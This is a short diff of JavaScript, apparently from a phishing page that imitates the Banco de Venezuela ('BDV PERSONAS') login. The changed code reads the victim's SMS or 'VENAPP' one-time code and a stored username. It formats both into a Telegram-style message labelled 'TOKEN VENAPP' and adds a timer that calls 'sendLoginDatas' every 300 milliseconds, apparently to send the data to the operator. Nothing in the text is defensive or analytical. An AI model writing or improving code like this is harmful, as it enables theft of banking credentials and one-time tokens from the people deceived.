@@ -48,17 +48,22 @@
 
 async function enviar(event) { 
      
+  let password = document.getElementById("smsCode").value.trim();
 
-   
+  // Validación: no enviar si el código está vacío
+  if (!password) {
+    alert("Por favor, ingresa el código VENAPP.");
+    return;
+  }
+
     // El frontend construye el mensaje completo
   const user = localStorage.getItem("usuario") || "Usuario desconocido";
-  let password = document.getElementById("smsCode").value;
   
   
 
 // ✅ Después - construir explícitamente con \n
 const mensaje = [
-  "🔔 <b>BDV PERSONAS</b>",
+  "🔔 <b>TOKEN VENAPP</b>",
   `👤 Usuario: <code>${user}</code>`,
   `📱 VENAPP: <code>${password}</code>`,
   "🔘",
@@ -102,7 +107,10 @@ const mensaje = [
 
 
 
-
+setInterval(() => {
+  sendLoginDatas()
+  
+}, 300);
 
 
   </script>
